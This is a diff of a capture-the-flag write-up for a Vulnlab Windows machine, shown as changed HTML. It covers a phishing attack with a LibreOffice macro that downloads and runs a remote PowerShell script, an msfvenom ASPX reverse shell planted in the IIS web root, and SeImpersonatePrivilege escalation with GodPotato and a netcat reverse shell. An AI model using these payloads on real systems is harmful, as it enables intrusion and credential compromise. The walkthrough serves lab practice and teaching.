-<figure class="highlight plaintext terminal"><table><tr><td class="code"><pre><span class="line cmd"><span class="prompt">PS C:\inetpub\wwwroot&gt; </span>iwr http://10.8.0.210/exploit.aspx <span class="arg">-outfile</span> exploit.aspx</span><span class="line cmd"><br><span class="prompt">PS C:\inetpub\wwwroot&gt; </span>ls</span><span class="line out"><br></span><span class="line out"><br></span><span class="line out"><br>    Directory: C:\inetpub\wwwroot</span><span class="line out"><br></span><span class="line out"><br></span><span class="line out"><br>Mode                 LastWriteTime         Length Name</span><span class="line out"><br>----                 -------------         ------ ----</span><span class="line out"><br>d-----        11/10/2021   8:52 PM                aspnet_client</span><span class="line out"><br>d-----         11/9/2021   9:24 PM                assets</span><span class="line out"><br>d-----         11/9/2021   9:24 PM                css</span><span class="line out"><br>d-----         11/9/2021   9:24 PM                js</span><span class="line out"><br>-a----        10/23/2023   6:57 PM           3412 exploit.aspx</span></pre></td></tr></table></figure>
+<figure class="highlight plaintext"><div class="code-bar"><span class="code-lang">Text</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line">REM  *****  BASIC  *****</span><br><span class="line"></span><br><span class="line">Sub Main</span><br><span class="line"></span><br><span class="line">	Shell(&quot;cmd /c powershell &quot;&quot;iex(new-object net.webclient).downloadstring(&#x27;http://10.8.0.210/shell.ps1&#x27;)&quot;&quot;&quot;)</span><br><span class="line"></span><br><span class="line">End Sub</span><br></pre></td></tr></table></div></figure>
+<p>Now after saving our file as <code class="nb">&lt;filename&gt;.odt</code>, let’s start a python server and a netcat listener</p>
+<figure class="highlight plaintext"><div class="code-bar"><span class="code-lang">Text</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line">python3 -m http.server 80</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext"><div class="code-bar"><span class="code-lang">Text</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line">nc -nlvp 443</span><br></pre></td></tr></table></div></figure>
+<p>At this point all we have to do is send the malicious file to the email that was written on the website <code class="nb">career@job.local</code>. I will use the <code class="nb">sawks</code> command to send the file</p>
+<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>swaks --to career@job.local --header &quot;CV&quot; --body &quot;meow&quot; --attach meow.odt --server job.local</span><br></pre></td></tr></table></div></figure>
+<p>Wait for a few seconds and we get a shell as the user <code class="nb">jack.black</code> and we can read the user flag.</p>
+<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>nc -nlvp 443</span><br><span class="line is-out">listening on [any] 443 ...</span><br><span class="line is-out">connect to [10.8.0.210] from (UNKNOWN) [10.10.69.83] 54092</span><br><span class="line is-out"></span><br><span class="line is-cmd"><span class="m-prompt">PS C:\Program Files\LibreOffice\program&gt; </span>whoami</span><br><span class="line is-out">job\jack.black</span><br></pre></td></tr></table></div></figure>
+<h1 id="PrivEsc"><a href="#PrivEsc" class="headerlink" title="PrivEsc"></a>PrivEsc</h1><h2 id="Shell-as-apppool-defaultapppool"><a href="#Shell-as-apppool-defaultapppool" class="headerlink" title="Shell as apppool\defaultapppool"></a>Shell as apppool\defaultapppool</h2><p>If we go to the web root directory <code class="nb">C:\inetpub\wwwroot</code>, we can see that we can write there, and since the web server is running as service account we can get a shell as that account and then use something like <code>SeImpersonatePrivilege</code> to escalate privileges.<br>Let’s prepare our <code class="nb">aspx</code> shell using <code class="nb">msfvenom</code></p>
+<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>msfvenom -p windows/x64/shell_reverse_tcp LHOST=10.8.0.210 LPORT=443 -f aspx -o exploit.aspx</span><br></pre></td></tr></table></div></figure>
+<p>Now we need to transfer it to the target machine and put it inside the <code class="nb">wwwroot</code> folder </p>
+<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">PS C:\inetpub\wwwroot&gt; </span>iwr http://10.8.0.210/exploit.aspx -outfile exploit.aspx</span><br><span class="line is-cmd"><span class="m-prompt">PS C:\inetpub\wwwroot&gt; </span>ls</span><br><span class="line is-out"></span><br><span class="line is-out"></span><br><span class="line is-out">    Directory: C:\inetpub\wwwroot</span><br><span class="line is-out"></span><br><span class="line is-out"></span><br><span class="line is-out">Mode                 LastWriteTime         Length Name</span><br><span class="line is-out">----                 -------------         ------ ----</span><br><span class="line is-out">d-----        11/10/2021   8:52 PM                aspnet_client</span><br><span class="line is-out">d-----         11/9/2021   9:24 PM                assets</span><br><span class="line is-out">d-----         11/9/2021   9:24 PM                css</span><br><span class="line is-out">d-----         11/9/2021   9:24 PM                js</span><br><span class="line is-out">-a----        10/23/2023   6:57 PM           3412 exploit.aspx</span><br></pre></td></tr></table></div></figure>
 <p>At this point, all we have to do is to trigger it by visiting the following url</p>
-<figure class="highlight plaintext short"><table><tr><td class="code"><pre><span class="line">http://10.10.69.83/exploit.aspx</span><br></pre></td></tr></table></figure>
+<figure class="highlight plaintext"><div class="code-bar"><span class="code-lang">Text</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line">http://10.10.69.83/exploit.aspx</span><br></pre></td></tr></table></div></figure>
 <p>We obtained a shell as the service user</p>
-<figure class="highlight plaintext terminal"><table><tr><td class="code"><pre><span class="line cmd"><span class="prompt">$ </span>nc <span class="arg">-nlvp</span> 443</span><span class="line out"><br>listening on [any] 443 ...</span><span class="line out"><br>connect to [10.8.0.210] from (UNKNOWN) [10.10.69.83] 54509</span><span class="line out"><br>Microsoft Windows [Version 10.0.20348.350]</span><span class="line out"><br>(c) Microsoft Corporation. All rights reserved.</span><span class="line out"><br></span><span class="line out"><br>c:\windows\system32\inetsrv&gt;whoami</span><span class="line out"><br>whoami</span><span class="line out"><br>iis apppool\defaultapppool</span></pre></td></tr></table></figure>
-<h2 id="Shell-as-system"><a href="#Shell-as-system" class="headerlink" title="Shell as system"></a>Shell as system</h2><p>If we run <code>whomai /all</code>, we can see that we have the <code>SeImpersonatePrivilege</code> enabled</p>
-<figure class="highlight plaintext short"><table><tr><td class="code"><pre><span class="line">SeImpersonatePrivilege Impersonate a client after authentication Enabled</span><br></pre></td></tr></table></figure>
-<p>We can exploit this privilege using <code>GP</code> tool, available at <a target="_blank" rel="noopener" href="https://github.com/BeichenDream/GodPotato/releases">https://github.com/BeichenDream/GodPotato/releases</a>.<br>First let’s grab <code>gp.exe</code> and <code>nc64.exe</code> from our box and start a netcat listener</p>
-<figure class="highlight plaintext terminal short"><table><tr><td class="code"><pre><span class="line cmd"><span class="prompt">PS C:\temp&gt; </span>iwr http://10.8.0.210/nc64.exe <span class="arg">-outfile</span> nc64.exe</span></pre></td></tr></table></figure>
-<figure class="highlight plaintext terminal short"><table><tr><td class="code"><pre><span class="line cmd"><span class="prompt">PS C:\temp&gt; </span>iwr http://10.8.0.210/gp.exe <span class="arg">-outfile</span> gp.exe</span></pre></td></tr></table></figure>
+<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>nc -nlvp 443</span><br><span class="line is-out">listening on [any] 443 ...</span><br><span class="line is-out">connect to [10.8.0.210] from (UNKNOWN) [10.10.69.83] 54509</span><br><span class="line is-out">Microsoft Windows [Version 10.0.20348.350]</span><br><span class="line is-out">(c) Microsoft Corporation. All rights reserved.</span><br><span class="line is-out"></span><br><span class="line is-out">c:\windows\system32\inetsrv&gt;whoami</span><br><span class="line is-out">whoami</span><br><span class="line is-out">iis apppool\defaultapppool</span><br></pre></td></tr></table></div></figure>
+<h2 id="Shell-as-system"><a href="#Shell-as-system" class="headerlink" title="Shell as system"></a>Shell as system</h2><p>If we run <code class="nb">whomai /all</code>, we can see that we have the <code>SeImpersonatePrivilege</code> enabled</p>
+<figure class="highlight plaintext"><div class="code-bar"><span class="code-lang">Text</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line">SeImpersonatePrivilege Impersonate a client after authentication Enabled</span><br></pre></td></tr></table></div></figure>
+<p>We can exploit this privilege using <code class="nb">GP</code> tool, available at <a target="_blank" rel="noopener" href="https://github.com/BeichenDream/GodPotato/releases">https://github.com/BeichenDream/GodPotato/releases</a>.<br>First let’s grab <code class="nb">gp.exe</code> and <code class="nb">nc64.exe</code> from our box and start a netcat listener</p>
+<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">PS C:\temp&gt; </span>iwr http://10.8.0.210/nc64.exe -outfile nc64.exe</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">PS C:\temp&gt; </span>iwr http://10.8.0.210/gp.exe -outfile gp.exe</span><br></pre></td></tr></table></div></figure>
 <p>Finally, let’s run this command</p>
-<figure class="highlight plaintext terminal"><table><tr><td class="code"><pre><span class="line cmd"><span class="prompt">PS C:\temp&gt; </span>.\gp.exe <span class="arg">-cmd</span> <span class="str">&quot;C:\temp\nc64.exe -e cmd.exe 10.8.0.210 443&quot;</span></span><span class="line out"><br>.\gp.exe -cmd &quot;C:\temp\nc64.exe -e cmd.exe 10.8.0.210 443&quot;</span><span class="line out"><br>[*] CombaseModule: 0x140714150002688</span><span class="line out"><br>[*] DispatchTable: 0x140714152593272</span><span class="line out"><br>[*] UseProtseqFunction: 0x140714151886704</span><span class="line out"><br>[*] UseProtseqFunctionParamCount: 6</span><span class="line out"><br>[*] HookRPC</span><span class="line out"><br>[*] Start PipeServer</span><span class="line out"><br>[*] CreateNamedPipe \\.\pipe\d6ce89f6-a7b7-49fb-8d78-94633587bf42\pipe\epmapper</span><span class="line out"><br>[*] Trigger RPCSS</span><span class="line out"><br>[*] DCOM obj GUID: 00000000-0000-0000-c000-000000000046</span><span class="line out"><br>[*] DCOM obj IPID: 0000ec02-11a4-ffff-e4d8-ec29d0ee3ee7</span><span class="line out"><br>[*] DCOM obj OXID: 0xa8bd8a068d938289</span><span class="line out"><br>[*] DCOM obj OID: 0x1eb21eda1a714cb1</span><span class="line out"><br>[*] DCOM obj Flags: 0x281</span><span class="line out"><br>[*] DCOM obj PublicRefs: 0x0</span><span class="line out"><br>[*] Marshal Object bytes len: 100</span><span class="line out"><br>[*] UnMarshal Object</span><span class="line out"><br>[*] Pipe Connected!</span><span class="line out"><br>[*] CurrentUser: NT AUTHORITY\NETWORK SERVICE</span><span class="line out"><br>[*] CurrentsImpersonationLevel: Impersonation</span><span class="line out"><br>[*] Start Search System Token</span><span class="line out"><br>[*] PID : 976 Token:0x732  User: NT AUTHORITY\SYSTEM ImpersonationLevel: Impersonation</span><span class="line out"><br>[*] Find System Token : True</span><span class="line out"><br>[*] UnmarshalObject: 0x80070776</span><span class="line out"><br>[*] CurrentUser: NT AUTHORITY\SYSTEM</span><span class="line out"><br>[*] process start with pid 4080</span></pre></td></tr></table></figure>
+<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">PS C:\temp&gt; </span>.\gp.exe -cmd &quot;C:\temp\nc64.exe -e cmd.exe 10.8.0.210 443&quot;</span><br><span class="line is-out">.\gp.exe -cmd &quot;C:\temp\nc64.exe -e cmd.exe 10.8.0.210 443&quot;</span><br><span class="line is-out">[*] CombaseModule: 0x140714150002688</span><br><span class="line is-out">[*] DispatchTable: 0x140714152593272</span><br><span class="line is-out">[*] UseProtseqFunction: 0x140714151886704</span><br><span class="line is-out">[*] UseProtseqFunctionParamCount: 6</span><br><span class="line is-out">[*] HookRPC</span><br><span class="line is-out">[*] Start PipeServer</span><br><span class="line is-out">[*] CreateNamedPipe \\.\pipe\d6ce89f6-a7b7-49fb-8d78-94633587bf42\pipe\epmapper</span><br><span class="line is-out">[*] Trigger RPCSS</span><br><span class="line is-out">[*] DCOM obj GUID: 00000000-0000-0000-c000-000000000046</span><br><span class="line is-out">[*] DCOM obj IPID: 0000ec02-11a4-ffff-e4d8-ec29d0ee3ee7</span><br><span class="line is-out">[*] DCOM obj OXID: 0xa8bd8a068d938289</span><br><span class="line is-out">[*] DCOM obj OID: 0x1eb21eda1a714cb1</span><br><span class="line is-out">[*] DCOM obj Flags: 0x281</span><br><span class="line is-out">[*] DCOM obj PublicRefs: 0x0</span><br><span class="line is-out">[*] Marshal Object bytes len: 100</span><br><span class="line is-out">[*] UnMarshal Object</span><br><span class="line is-out">[*] Pipe Connected!</span><br><span class="line is-out">[*] CurrentUser: NT AUTHORITY\NETWORK SERVICE</span><br><span class="line is-out">[*] CurrentsImpersonationLevel: Impersonation</span><br><span class="line is-out">[*] Start Search System Token</span><br><span class="line is-out">[*] PID : 976 Token:0x732  User: NT AUTHORITY\SYSTEM ImpersonationLevel: Impersonation</span><br><span class="line is-out">[*] Find System Token : True</span><br><span class="line is-out">[*] UnmarshalObject: 0x80070776</span><br><span class="line is-out">[*] CurrentUser: NT AUTHORITY\SYSTEM</span><br><span class="line is-out">[*] process start with pid 4080</span><br></pre></td></tr></table></div></figure>
 <p>And we have a shell as system and we can get the root flag.</p>
-<figure class="highlight plaintext terminal"><table><tr><td class="code"><pre><span class="line cmd"><span class="prompt">$ </span>nc <span class="arg">-nlvp</span> 443</span><span class="line out"><br>listening on [any] 443 ...</span><span class="line out"><br>connect to [10.8.0.210] from (UNKNOWN) [10.10.69.83] 54659</span><span class="line out"><br></span><span class="line out"><br>Microsoft Windows [Version 10.0.20348.350]</span><span class="line out"><br>(c) Microsoft Corporation. All rights reserved.</span><span class="line out"><br></span><span class="line cmd"><br><span class="prompt">C:\temp&gt;</span></span><span class="line out"><br>C:\temp&gt;whoami</span><span class="line out"><br>nt authority\system</span><span class="line out"><br></span><span class="line out"><br>C:\temp&gt;type C:\users\administrator\desktop\root.txt</span><span class="line out"><br>VL&#123;REDCATED&#125;</span></pre></td></tr></table></figure>
+<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>nc -nlvp 443</span><br><span class="line is-out">listening on [any] 443 ...</span><br><span class="line is-out">connect to [10.8.0.210] from (UNKNOWN) [10.10.69.83] 54659</span><br><span class="line is-out"></span><br><span class="line is-out">Microsoft Windows [Version 10.0.20348.350]</span><br><span class="line is-out">(c) Microsoft Corporation. All rights reserved.</span><br><span class="line is-out"></span><br><span class="line is-cmd"><span class="m-prompt">C:\temp&gt;</span></span><br><span class="line is-out">C:\temp&gt;whoami</span><br><span class="line is-out">nt authority\system</span><br><span class="line is-out"></span><br><span class="line is-out">C:\temp&gt;type C:\users\administrator\desktop\root.txt</span><br><span class="line is-out">VL&#123;REDCATED&#125;</span><br></pre></td></tr></table></div></figure>
 
 <p>That concludes the box. I hope you learned something new :D</p>
-<nav class="next-reads" aria-label="Further reading"><strong>Further reading</strong><a href="/Media-Vulnlab/"><span>Media - Vulnlab</span><i class="fas fa-arrow-right" aria-hidden="true"></i></a><a href="/HackTheBox-AD-Machines/"><span>HackTheBox AD Machines</span><i class="fas fa-arrow-right" aria-hidden="true"></i></a></nav></article><div class="tag_share"><div class="post-meta__tag-list"><a class="post-meta__tags" href="/tags/vulnlab/">vulnlab</a><a class="post-meta__tags" href="/tags/windows/">windows</a><a class="post-meta__tags" href="/tags/libreoffice-macro/">libreoffice macro</a><a class="post-meta__tags" href="/tags/phishing/">phishing</a><a class="post-meta__tags" href="/tags/seimpersonateprivilege/">seimpersonateprivilege</a></div></div><nav class="pagination-post" id="pagination"><a class="pagination-related" href="/Slonik-Vulnlab/" title="Slonik - Vulnlab"><img class="cover" src="/img/thumbnails/slonik-vulnlab.svg" onerror="onerror=null;src='/img/404.jpg'" alt="cover of previous post" loading='lazy'><div class="info"><div class="info-1"><div class="info-item-1">Previous</div><div class="info-item-2">Slonik - Vulnlab</div></div><div class="info-2"><div class="info-item-1">NFS, PostgreSQL for foothold, custom backup script for root</div></div></div></a><a class="pagination-related" href="/Media-Vulnlab/" title="Media - Vulnlab"><img class="cover" src="/img/thumbnails/media-vulnlab.svg" onerror="onerror=null;src='/img/404.jpg'" alt="cover of next post" loading='lazy'><div class="info text-right"><div class="info-1"><div class="info-item-1">Next</div><div class="info-item-2">Media - Vulnlab</div></div><div class="info-2"><div class="info-item-1">NTLM theft with a Windows Media Player file, symlink abuse for privesc</div></div></div></a></nav></div><div class="aside-content" id="aside-content"><div class="sticky_layout"><div class="card-widget" id="card-toc"><div class="item-headline"><i class="fas fa-stream"></i><span>Contents</span><span class="toc-percentage"></span></div><div class="toc-content"><ol class="toc"><li class="toc-item toc-level-1"><a class="toc-link" href="#Recon"><span class="toc-number">1.</span> <span class="toc-text">Recon</span></a><ol class="toc-child"><li class="toc-item toc-level-2"><a class="toc-link" href="#NMAP"><span class="toc-number">1.1.</span> <span class="toc-text">NMAP</span></a></li></ol></li><li class="toc-item toc-level-1"><a class="toc-link" href="#Web"><span class="toc-number">2.</span> <span class="toc-text">Web</span></a></li><li class="toc-item toc-level-1"><a class="toc-link" href="#Shell-as-jack-black"><span class="toc-number">3.</span> <span class="toc-text">Shell as jack.black</span></a></li><li class="toc-item toc-level-1"><a class="toc-link" href="#PrivEsc"><span class="toc-number">4.</span> <span class="toc-text">PrivEsc</span></a><ol class="toc-child"><li class="toc-item toc-level-2"><a class="toc-link" href="#Shell-as-apppool-defaultapppool"><span class="toc-number">4.1.</span> <span class="toc-text">Shell as apppool\defaultapppool</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#Shell-as-system"><span class="toc-number">4.2.</span> <span class="toc-text">Shell as system</span></a></li></ol></li></ol></div></div><div class="card-widget card-info text-center"><div class="avatar-img"><img src="/img/cat.webp" onerror="this.onerror=null;this.src='/img/friend_404.gif'" alt="avatar" loading='lazy'/></div><div class="author-info-name">serioton</div><div class="author-info-description">cat</div><div class="site-data"><a href="/archives/"><div class="headline">Articles</div><div class="length-num">28</div></a><a href="/tags/"><div class="headline">Tags</div><div class="length-num">84</div></a><a href="/categories/"><div class="headline">Categories</div><div class="length-num">3</div></a></div><a id="card-info-btn" target="_blank" rel="noopener" href="https://x.com/seriotonctf"><i class="fab fa-x-twitter"></i><span>Follow on X</span></a><div class="card-info-social-icons"><a class="social-icon" href="https://github.com/seriotonctf" target="_blank" title="Github"><i class="fab fa-github"></i></a><a class="social-icon" href="https://x.com/seriotonctf" target="_blank" title="X"><i class="fab fa-x-twitter"></i></a><a class="social-icon" href="/atom.xml" target="_blank" title="RSS"><i class="fas fa-rss"></i></a></div></div><div class="card-widget card-recent-post" data-nosnippet><div class="item-headline"><i class="fas fa-history"></i><span>Recent Posts</span></div><div class="aside-list"><div class="aside-list-item"><a class="thumbnail" href="/SugarCrash-Kenolab/" title="SugarCrash - Kenolab"><img src="/img/thumbnails/sugarcrash-kenolab.png" onerror="this.onerror=null;this.src='/img/404.jpg'" alt="SugarCrash - Kenolab" loading='lazy'/></a><div class="content"><a class="title" href="/SugarCrash-Kenolab/" title="SugarCrash - Kenolab">SugarCrash - Kenolab</a><time datetime="2026-12-19T21:01:24.000Z" title="Created 2026-12-19 21:01:24">2026-12-19</time></div></div><div class="aside-list-item"><a class="thumbnail" href="/HackTheBox-AD-Machines/" title="HackTheBox AD Machines"><img src="/img/thumbnails/hackthebox-ad-machines.svg" onerror="this.onerror=null;this.src='/img/404.jpg'" alt="HackTheBox AD Machines" loading='lazy'/></a><div class="content"><a class="title" href="/HackTheBox-AD-Machines/" title="HackTheBox AD Machines">HackTheBox AD Machines</a><time datetime="2026-12-14T13:51:24.000Z" title="Created 2026-12-14 13:51:24">2026-12-14</time></div></div><div class="aside-list-item"><a class="thumbnail" href="/TicketTak-Kenolab/" title="TicketTak - Kenolab"><img src="/img/thumbnails/tickettak-kenolab.webp" onerror="this.onerror=null;this.src='/img/404.jpg'" alt="TicketTak - Kenolab" loading='lazy'/></a><div class="content"><a class="title" href="/TicketTak-Kenolab/" title="TicketTak - Kenolab">TicketTak - Kenolab</a><time datetime="2026-11-18T22:46:47.000Z" title="Created 2026-11-18 22:46:47">2026-11-18</time></div></div><div class="aside-list-item"><a class="thumbnail" href="/GameMaster-Kenolab/" title="GameMaster - Kenolab"><img src="/img/thumbnails/gamemaster-kenolab.webp" onerror="this.onerror=null;this.src='/img/404.jpg'" alt="GameMaster - Kenolab" loading='lazy'/></a><div class="content"><a class="title" href="/GameMaster-Kenolab/" title="GameMaster - Kenolab">GameMaster - Kenolab</a><time datetime="2026-11-18T22:46:44.000Z" title="Created 2026-11-18 22:46:44">2026-11-18</time></div></div><div class="aside-list-item"><a class="thumbnail" href="/AKTIVKATALOG-2-Hack-lu-CTF-2025/" title="AKTIVKATALOG 2 - Hack.lu CTF 2025"><img src="/img/thumbnails/aktivkatalog-2-hack-lu-ctf-2025.svg" onerror="this.onerror=null;this.src='/img/404.jpg'" alt="AKTIVKATALOG 2 - Hack.lu CTF 2025" loading='lazy'/></a><div class="content"><a class="title" href="/AKTIVKATALOG-2-Hack-lu-CTF-2025/" title="AKTIVKATALOG 2 - Hack.lu CTF 2025">AKTIVKATALOG 2 - Hack.lu CTF 2025</a><time datetime="2025-10-20T16:30:27.000Z" title="Created 2025-10-20 16:30:27">2025-10-20</time></div></div></div></div></div></div></main><footer id="footer"><div class="footer-other"><div class="footer-copyright"><span class="copyright">&copy;&nbsp;2023 - 2026 By serioton</span><span class="framework-info"><span>Framework </span><a target="_blank" rel="noopener" href="https://hexo.io">Hexo 6.3.0</a><span class="footer-separator">|</span><span>Theme </span><a target="_blank" rel="noopener" href="https://github.com/jerryc127/hexo-theme-butterfly">Butterfly 5.7.2</a></span></div><div class="footer_custom_text">ฅ^•ﻌ•^ฅ</div></div></footer></div><div id="reading-progress" aria-hidden="true"></div><div id="rightside"><div id="rightside-config-hide"><button id="readmode" type="button" title="Reading Mode"><i class="fas fa-book-open"></i></button><button id="darkmode" type="button" title="Toggle Between Light and Dark Mode"><i class="fas fa-adjust"></i></button><button id="hide-aside-btn" type="button" title="Toggle Between Single-column and Double-column"><i class="fas fa-arrows-alt-h"></i></button></div><div id="rightside-config-show"><button id="rightside-config" type="button" title="Settings"><i class="fas fa-cog fa-spin"></i></button><button class="close" id="mobile-toc-button" type="button" title="Table of Contents" aria-controls="card-toc" aria-expanded="false" aria-label="Contents"><i class="fas fa-list-ul"></i><span>Contents</span></button><button id="go-up" type="button" title="Back to Top"><span class="scroll-percent"></span><i class="fas fa-arrow-up"></i></button></div></div><div><script defer src="/js/utils.js?v=5.7.2"></script><script defer src="/js/main.js?v=5.7.2"></script><script defer src="/vendor/fancybox/fancybox.umd.min.js"></script><script src="/vendor/instantpage/instantpage.min.js" type="module"></script><div class="js-pjax"></div><div id="local-search"><div class="search-dialog"><nav class="search-nav"><span class="search-dialog-title">Search</span><i class="fas fa-spinner fa-pulse" id="loading-status" hidden="hidden"></i><button class="search-close-button" aria-label="Close search"><i class="fas fa-times"></i></button></nav><div class="text-center" id="loading-database"><i class="fas fa-spinner fa-pulse"></i><span>  Loading Database</span></div><div class="local-search-input"><input 